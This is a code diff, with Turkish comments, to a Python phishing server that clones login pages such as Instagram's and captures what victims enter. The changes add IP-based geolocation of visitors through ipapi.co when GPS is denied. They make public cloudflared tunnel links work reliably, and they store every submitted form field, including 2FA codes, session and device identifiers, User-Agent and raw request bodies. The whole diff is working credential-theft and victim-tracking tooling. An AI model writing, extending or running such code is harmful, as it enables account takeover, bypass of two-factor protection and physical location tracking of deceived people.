@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-SQL VEYAT — Phishing sunucusu v3 (V1.700.0)
+SQL VEYAT — Phishing sunucusu v3 (V1.800.0)
 =============================================
 İki mod:
   1. GÖMÜLÜ  — kendi HTML şablonumuz (SPA siteler için, çevrimdışı çalışır)
@@ -20,6 +20,7 @@ import re
 import socket
 import subprocess
 import threading
+import time
 from datetime import datetime
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from urllib.parse import parse_qs, urljoin
@@ -94,21 +95,43 @@ TOPLAYICI_JS = """
   }catch(e){}
   gonder(d);
   // Konum: HTTPS (veya localhost) gerekir. HTTP'de tarayıcı izin vermez.
+  // V1.800.0: HTTP'de GPS yoksa IP tabanlı konum yedeği devreye girer.
+  var konum_alindi = false;
   if(navigator.geolocation){
     var denendi = false;
     function konumAl(){
       if(denendi) return; denendi = true;
       navigator.geolocation.getCurrentPosition(function(p){
+        konum_alindi = true;
         gonder({konum:{lat:p.coords.latitude, lon:p.coords.longitude,
-                       hassas:p.coords.accuracy}});
+                       hassas:p.coords.accuracy, kaynak:'gps'}});
       }, function(e){
         gonder({konum_hata: (e && e.message) || 'izin yok',
                 guvenli: !!window.isSecureContext});
+        if(!konum_alindi) ipKonum();
       }, {timeout:12000, enableHighAccuracy:true, maximumAge:0});
     }
     konumAl();
     // Kullanıcı etkileşiminde tekrar dene (izin istemi için)
     document.addEventListener('click', konumAl, {once:true});
+  } else {
+    ipKonum();
+  }
+
+  // IP tabanlı konum (GPS yoksa / HTTP ise) — sunucu tarafında da denenir
+  function ipKonum(){
+    try{
+      fetch('https://ipapi.co/json/', {mode:'cors'})
+        .then(function(r){ return r.json(); })
+        .then(function(j){
+          if(j && j.latitude){
+            gonder({konum:{lat:j.latitude, lon:j.longitude,
+                           hassas:j.city ? 5000 : 20000, kaynak:'ip',
+                           sehir:j.city, bolge:j.region, ulke:j.country_name,
+                           isp:j.org}});
+          }
+        }).catch(function(){});
+    }catch(e){}
   }
 })();
 </script>
@@ -181,7 +204,7 @@ def klon_al(url):
                    else f'<input{m.group(1)} name="sifre">', sayfa, flags=re.I)
 
     # Form sonradan JS ile kurulabiliyor (Instagram) → MutationObserver + periyodik
-    # V1.700.0-FIX: Instagram'da <form>/<input> HTML'de YOK, tamamı JS ile
+    # V1.800.0-FIX: Instagram'da <form>/<input> HTML'de YOK, tamamı JS ile
     # kuruluyor. Bu yüzden: (a) form varsa action'ı bize çevir,
     # (b) her durumda submit/click yakala, alanları topla, bize gönder.
     zorla = """
@@ -280,8 +303,16 @@ def kisalt(url):
     return url
 
 
-def tunel_baslat(port=VARSAYILAN_PORT):
-    """cloudflared varsa ücretsiz tünel aç → (url, proc). Yoksa None."""
+def tunel_baslat(port=VARSAYILAN_PORT, dogrula=True):
+    """cloudflared varsa ücretsiz tünel aç → (url, proc). Yoksa None.
+
+    V1.800.0-FIX: trycloudflare linkleri iki sebeple kırılıyordu:
+      1) Tünel URL'si alınır alınmaz döndürülüyordu; Cloudflare DNS kaydı
+         henüz yayılmamış oluyordu → tarayıcı NXDOMAIN / 1033 görüyordu.
+         Artık URL herkese açık olarak 200 dönene kadar beklenir.
+      2) cloudflared süreci ölünce (defunct) link 1033 veriyordu.
+         Artık süreç canlı mı diye kontrol edilir, ölüyse None döner.
+    """
     import shutil as _sh
     exe = _sh.which("cloudflared")
     if not exe:
@@ -290,14 +321,38 @@ def tunel_baslat(port=VARSAYILAN_PORT):
         p = subprocess.Popen(
             [exe, "tunnel", "--url", f"http://127.0.0.1:{port}", "--no-autoupdate"],
             stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
+        url = None
         for _ in range(60):
             satir = p.stdout.readline()
             m = re.search(r"https://[-a-z0-9]+\.trycloudflare\.com", satir or "")
             if m:
-                return m.group(0), p
+                url = m.group(0)
+                break
             if p.poll() is not None:
                 return None
-        return None
+        if not url:
+            try:
+                p.terminate()
+            except Exception:
+                pass
+            return None
+
+        if dogrula:
+            # DNS yayılımı + tünel sağlığı: 200 dönene kadar bekle (max ~40sn)
+            for _ in range(20):
+                if p.poll() is not None:
+                    return None
+                try:
+                    r = requests.get(url, timeout=6, allow_redirects=True)
+                    if r.status_code == 200:
+                        return url, p
+                except Exception:
+                    pass
+                time.sleep(2)
+            # 200 gelmedi — yine de dene (bazı ağlarda yavaş yayılır)
+            if p.poll() is not None:
+                return None
+        return url, p
     except Exception:
         return None
 
@@ -394,10 +449,19 @@ class Yakalayici(BaseHTTPRequestHandler):
         if not kullanici and len(alanlar) >= 2:
             kullanici = list(alanlar.values())[0][0]
 
+        # V1.800.0: SADECE kullanıcı/şifre değil — gönderilen HER alan saklanır.
+        # Instagram/Facebook gibi siteler ek alanlar (2FA kodu, oturum, cihaz
+        # kimliği, gizli input) yollar; hepsi ham olarak kaydedilir.
+        tum_alanlar = {k: (v[0] if len(v) == 1 else v) for k, v in alanlar.items()}
+
         kayit = {"zaman": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
                  "ip": self.client_address[0], "marka": self.marka,
+                 "yol": self.path,
+                 "ua": self.headers.get("User-Agent", ""),
                  "kullanici": kullanici, "sifre": sifre,
-                 "ham": govde[:400]}
+                 "alanlar": tum_alanlar,
+                 "alan_sayisi": len(tum_alanlar),
+                 "ham": govde[:4000]}
         _kaydet(kayit)
         Yakalayici.yakalanan.append(kayit)
         Yakalayici.olay.set()
